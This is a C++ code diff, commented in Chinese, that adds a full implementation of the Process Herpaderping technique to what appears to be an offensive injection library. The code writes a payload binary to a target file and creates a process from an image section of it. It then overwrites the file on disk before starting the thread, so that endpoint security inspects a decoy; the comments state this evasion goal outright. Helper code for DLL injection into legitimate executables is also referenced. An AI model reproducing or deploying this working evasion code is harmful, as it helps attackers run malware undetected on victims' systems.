@@ -82,6 +82,60 @@ typedef BOOL (WINAPI* CreateProcessInternalW_t)(
     HANDLE hFile
 );
 
+// ── HerpaderpNative 新增: Johnny Shaw 原版核心 NT API ──
+
+// NtCreateSection —— SEC_IMAGE 映射是关键：把文件映像成 section，内核缓存 section 对象
+typedef NTSTATUS (NTAPI* NtCreateSection_t)(
+    PHANDLE SectionHandle,
+    ULONG DesiredAccess,
+    PVOID ObjectAttributes,           // 可选 NULL
+    PVOID MaximumSize,                // PLARGE_INTEGER 可选 NULL
+    ULONG SectionProtection,          // PAGE_READONLY
+    ULONG AllocationAttributes,       // SEC_IMAGE = 0x10000000
+    HANDLE FileHandle                 // 关键: 我们的 target 文件句柄
+);
+
+// NtCreateProcessEx —— 用 Section handle 创建进程（不用路径）
+typedef NTSTATUS (NTAPI* NtCreateProcessEx2_t)(
+    PHANDLE ProcessHandle,
+    ULONG DesiredAccess,
+    PVOID ObjectAttributes,
+    HANDLE ParentProcess,
+    ULONG Flags,                      // PROCESS_CREATE_FLAGS_INHERIT_HANDLES = 0x00000001
+    HANDLE SectionHandle,             // 关键: NtCreateSection 返回的 handle
+    HANDLE DebugPort,
+    HANDLE ExceptionPort,
+    ULONG AttributeFlags
+);
+
+// NtCreateThreadEx —— 显式指定入口 RVA（不是走 CreateProcess 的默认）
+typedef NTSTATUS (NTAPI* NtCreateThreadEx_t)(
+    PHANDLE ThreadHandle,
+    ULONG DesiredAccess,
+    PVOID ObjectAttributes,
+    HANDLE ProcessHandle,
+    PVOID StartRoutine,               // 线程入口地址
+    PVOID Argument,
+    ULONG CreateSuspended,            // 0 = 立即运行, 1 = THREAD_CREATE_SUSPENDED
+    SIZE_T ZeroBits,                  // 0
+    SIZE_T SizeOfStackCommit,         // 0
+    SIZE_T SizeOfStackReserve,        // 0
+    PVOID AttributeList               // 可选 NULL
+);
+
+#ifndef SECTION_ALL_ACCESS
+#define SECTION_ALL_ACCESS 0x000F001F
+#endif
+#ifndef SEC_IMAGE
+#define SEC_IMAGE 0x10000000
+#endif
+#ifndef PROCESS_CREATE_FLAGS_INHERIT_HANDLES
+#define PROCESS_CREATE_FLAGS_INHERIT_HANDLES 0x00000001
+#endif
+#ifndef THREAD_CREATE_SUSPENDED
+#define THREAD_CREATE_SUSPENDED 0x00000001
+#endif
+
 // ntdll 句柄缓存（进程生命周期内只 Load 一次）
 static HMODULE GetNtdll() {
     static HMODULE cached = nullptr;
@@ -393,6 +447,236 @@ Result HerpaderpAutoInjectDll(const wchar_t* dllPath) {
     std::wstring pe = FindLegitimatePe();
     if (pe.empty()) { Result r; r.error = L"找不到可用的合法 PE"; return r; }
     return HerpaderpAndInjectDll(pe.c_str(), dllPath);
+}
+
+// ── HerpaderpNative 辅助: PE 头入口 RVA 解析 ──
+// 从文件 handle 读取 PE 头，返回 AddressOfEntryPoint (RVA) + 可选 ImageBase
+static bool ParsePeHeader(HANDLE hFile, DWORD* outEntryRva, ULONG64* outImageBase = nullptr) {
+    if (hFile == INVALID_HANDLE_VALUE) return false;
+    LONG off = SetFilePointer(hFile, 0, nullptr, FILE_BEGIN);
+    if (off != 0) return false;
+
+    // 读 DOS header
+    BYTE dosHdr[64] = {};
+    DWORD read = 0;
+    if (!ReadFile(hFile, dosHdr, 64, &read, nullptr)) return false;
+    if (read < 64 || dosHdr[0] != 'M' || dosHdr[1] != 'Z') return false;
+
+    // e_lfanew 在 DOS header 偏移 0x3C
+    DWORD e_lfanew = *(DWORD*)(dosHdr + 0x3C);
+
+    // 跳到 PE 头起始
+    SetFilePointer(hFile, e_lfanew, nullptr, FILE_BEGIN);
+    DWORD peOff = e_lfanew;
+
+    // 读 PE 签名 + COFF header (24 字节) + OptionalHeader
+    BYTE peData[512] = {};
+    if (!ReadFile(hFile, peData, 512, &read, nullptr)) return false;
+    if (read < 4) return false;
+
+    // PE\0\0 签名
+    if (memcmp(peData, "PE\0\0", 4) != 0) return false;
+
+    // COFF header 从偏移 4 开始: NumberOfSections(2) + TimeDateStamp(4) + PointerToSymbolTable(4) + NumberOfSymbols(4) + SizeOfOptionalHeader(2) + Characteristics(2) = 20 字节
+    WORD sizeOfOptionalHeader = *(WORD*)(peData + 20);
+    BYTE* optHdr = peData + 24;
+    if (read < 24 + sizeOfOptionalHeader) return false;
+
+    WORD magic = *(WORD*)optHdr;
+    DWORD entryRva = 0;
+    ULONG64 imageBase = 0;
+
+    // OptionalHeader.AddressOfEntryPoint 在 COFF OptionalHeader 里固定偏移 16
+    entryRva = *(DWORD*)(optHdr + 16);
+
+    if (magic == 0x10B /* PE32 */) {
+        // ImageBase 在 PE32 OptionalHeader 偏移 28
+        imageBase = *(ULONG*)(optHdr + 28);
+    } else if (magic == 0x20B /* PE32+ */) {
+        // ImageBase 在 PE32+ OptionalHeader 偏移 24 (64 位)
+        imageBase = *(ULONGLONG*)(optHdr + 24);
+    } else {
+        // 不认识的 OptionalHeader Magic
+        return false;
+    }
+
+    if (outEntryRva) *outEntryRva = entryRva;
+    if (outImageBase) *outImageBase = imageBase;
+    return true;
+}
+
+// 按句柄复制文件（不占满，逐块读 src 写 dst）
+static bool CopyFileByHandle(HANDLE hSrc, HANDLE hDst) {
+    SetFilePointer(hSrc, 0, nullptr, FILE_BEGIN);
+    SetFilePointer(hDst, 0, nullptr, FILE_BEGIN);
+    BYTE buf[65536];
+    DWORD rd = 0;
+    DWORD written = 0;
+    while (ReadFile(hSrc, buf, sizeof(buf), &rd, nullptr) && rd > 0) {
+        if (!WriteFile(hDst, buf, rd, &written, nullptr) || written != rd) return false;
+    }
+    return true;
+}
+
+// 独立磁盘擦写工具：把 filePath 开头 patternLen 字节用 0x00 或随机字节覆盖
+bool OverwriteFileWithPattern(const wchar_t* filePath, bool useRandomBytes, DWORD patternLen) {
+    if (!filePath || !patternLen) return false;
+    HANDLE h = CreateFileW(filePath, GENERIC_WRITE | SYNCHRONIZE,
+                           FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                           nullptr, OPEN_ALWAYS, 0, nullptr);
+    if (h == INVALID_HANDLE_VALUE) return false;
+    BYTE* buf = new BYTE[patternLen];
+    if (useRandomBytes) {
+        // 简单的 "随机" —— 用 GetTickCount 当 seed 做 xorshift，不引 rand()
+        DWORD seed = GetTickCount();
+        for (DWORD i = 0; i < patternLen; i++) {
+            seed ^= seed << 13; seed ^= seed >> 17; seed ^= seed << 5;
+            buf[i] = (BYTE)(seed & 0xFF);
+        }
+    } else {
+        memset(buf, 0x00, patternLen);
+    }
+    DWORD w = 0;
+    BOOL ok = WriteFile(h, buf, patternLen, &w, nullptr) && (w == patternLen);
+    FlushFileBuffers(h);
+    delete[] buf;
+    CloseHandle(h);
+    return ok;
+}
+
+// ── HerpaderpNative 完整实现 ──
+Result HerpaderpNative(const wchar_t* sourceBin,
+                       const wchar_t* targetFile,
+                       bool obfuscateDisk,
+                       bool resumeNow) {
+    Result r;
+    if (!sourceBin || !targetFile) { r.error = L"参数无效"; return r; }
+
+    auto pNtCreateSection = (NtCreateSection_t)GetProcAddress(GetNtdll(), "NtCreateSection");
+    auto pNtCreateProcessEx = (NtCreateProcessEx2_t)GetProcAddress(GetNtdll(), "NtCreateProcessEx");
+    auto pNtCreateThreadEx = (NtCreateThreadEx_t)GetProcAddress(GetNtdll(), "NtCreateThreadEx");
+    if (!pNtCreateSection || !pNtCreateProcessEx || !pNtCreateThreadEx) {
+        r.error = L"ntdll 未导出 NtCreateSection/NtCreateProcessEx/NtCreateThreadEx";
+        return r;
+    }
+
+    // ── 步骤 1: 打开 Payload 源文件 ──
+    HANDLE hSrc = CreateFileW(sourceBin, GENERIC_READ,
+                              FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                              nullptr, OPEN_EXISTING, 0, nullptr);
+    if (hSrc == INVALID_HANDLE_VALUE) {
+        r.error = std::wstring(L"CreateFileW(source) 失败 ") + DbgLastError();
+        return r;
+    }
+
+    // ── 步骤 2: 创建 target 文件（擦写对象），写入 Payload 内容 ──
+    HANDLE hTgt = CreateFileW(targetFile, GENERIC_READ | GENERIC_WRITE | DELETE,
+                               FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                               nullptr, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, nullptr);
+    if (hTgt == INVALID_HANDLE_VALUE) {
+        r.error = std::wstring(L"CreateFileW(target) 失败 ") + DbgLastError();
+        CloseHandle(hSrc);
+        return r;
+    }
+    if (!CopyFileByHandle(hSrc, hTgt)) {
+        r.error = L"CopyFileByHandle 失败";
+        CloseHandle(hSrc); CloseHandle(hTgt);
+        return r;
+    }
+    CloseHandle(hSrc); hSrc = INVALID_HANDLE_VALUE;
+
+    // ── 步骤 3: 解析 PE 头，拿到 EntryPoint RVA（擦写前先算好，擦写后 PE 头被破坏就没法读了）──
+    DWORD entryRva = 0;
+    ULONG64 imageBaseExpected = 0;
+    if (!ParsePeHeader(hTgt, &entryRva, &imageBaseExpected) || entryRva == 0) {
+        r.error = L"PE 头解析失败（target 不是有效 PE？）";
+        CloseHandle(hTgt);
+        return r;
+    }
+
+    // ── 步骤 4: NtCreateSection —— 关键！用 SEC_IMAGE 把 target 文件映像成 section ──
+    HANDLE hSection = nullptr;
+    NTSTATUS st = pNtCreateSection(&hSection, SECTION_ALL_ACCESS, nullptr, nullptr,
+                                   PAGE_READONLY, SEC_IMAGE, hTgt);
+    if (!NT_SUCCESS(st)) {
+        r.error = std::wstring(L"NtCreateSection(SEC_IMAGE) 失败 status=0x%08X");
+        r.error += std::to_wstring(st);
+        CloseHandle(hTgt);
+        return r;
+    }
+
+    // ── 步骤 5: NtCreateProcessEx —— 用 Section handle 创建进程（不用路径） ──
+    HANDLE hProc = nullptr;
+    st = pNtCreateProcessEx(&hProc, PROCESS_ALL_ACCESS, nullptr,
+                            GetCurrentProcess(),
+                            PROCESS_CREATE_FLAGS_INHERIT_HANDLES,
+                            hSection, nullptr, nullptr, 0);
+    CloseHandle(hSection); hSection = nullptr;
+    if (!NT_SUCCESS(st)) {
+        r.error = std::wstring(L"NtCreateProcessEx 失败 status=0x%08X") + std::to_wstring(st);
+        CloseHandle(hTgt);
+        return r;
+    }
+    r.pid = GetProcessId(hProc);
+
+    // ── 步骤 6: 擦写磁盘 target 文件（PsSetCreateProcessNotifyRoutine 还没触发，进程刚创建没线程）──
+    if (obfuscateDisk) {
+        FlushFileBuffers(hTgt);
+        // 4KB 随机 pattern 擦文件头 + 0x00 把剩余部分清空
+        // 简单用我们的 OverwriteFileWithPattern（内部自己 reopen handle 写）
+        CloseHandle(hTgt);
+        hTgt = nullptr;
+        OverwriteFileWithPattern(targetFile, true /*random*/, 8192);
+        // 也可以把整个文件后面部分清零（这里只擦文件头，签名会被破坏但大小不变）
+        hTgt = CreateFileW(targetFile, GENERIC_READ | GENERIC_WRITE,
+                           FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                           nullptr, OPEN_EXISTING, 0, nullptr);
+    }
+
+    // ── 步骤 7: 查进程真实 ImageBase（可能和 PE 头上的 imageBase 不同（ASLR））──
+    PVOID imageBase = nullptr;
+    MEMORY_BASIC_INFORMATION mbi = {};
+    PVOID scan = nullptr;
+    while (VirtualQueryEx(hProc, scan, &mbi, sizeof(mbi))) {
+        if (mbi.Type == MEM_IMAGE && (mbi.State == MEM_COMMIT)) {
+            imageBase = mbi.AllocationBase;
+            break;
+        }
+        scan = (PVOID)((DWORD64)mbi.BaseAddress + mbi.RegionSize);
+        if (!scan || scan == mbi.BaseAddress) break;
+    }
+    if (!imageBase) {
+        r.error = L"VirtualQueryEx 找不到进程主模块基址";
+        if (hTgt) CloseHandle(hTgt);
+        TerminateProcess(hProc, 0); CloseHandle(hProc);
+        return r;
+    }
+
+    // ── 步骤 8: NtCreateThreadEx —— 这步触发 PsSetCreateProcessNotifyRoutineEx 回调 ──
+    // 回调触发时磁盘文件已经被我们擦写了 → EDR 看到的是假文件
+    LPTHREAD_START_ROUTINE startRoutine = (LPTHREAD_START_ROUTINE)(
+        (DWORD64)imageBase + (DWORD64)entryRva);
+
+    HANDLE hThread = nullptr;
+    st = pNtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, nullptr, hProc,
+                           startRoutine, nullptr,
+                           resumeNow ? 0 : THREAD_CREATE_SUSPENDED,
+                           0, 0, 0, nullptr);
+    if (!NT_SUCCESS(st)) {
+        r.error = std::wstring(L"NtCreateThreadEx 失败 status=0x%08X") + std::to_wstring(st);
+        if (hTgt) CloseHandle(hTgt);
+        TerminateProcess(hProc, 0); CloseHandle(hProc);
+        return r;
+    }
+
+    // ── 步骤 9: 关文件句柄 → IRP_MJ_CLEANUP 触发 → 擦写后的假文件被关闭 ──
+    // 进程已创建、线程已启动（或挂起），targetHandle 可以关了
+    if (hTgt) { FlushFileBuffers(hTgt); CloseHandle(hTgt); }
+    CloseHandle(hThread);   // resumeNow=true 时线程已经在跑，关句柄不影响
+    CloseHandle(hProc);     // caller 用 pid 重新 OpenProcess 或让进程自己结束
+
+    r.success = true;
+    return r;
 }
 
 } // namespace herpaderp
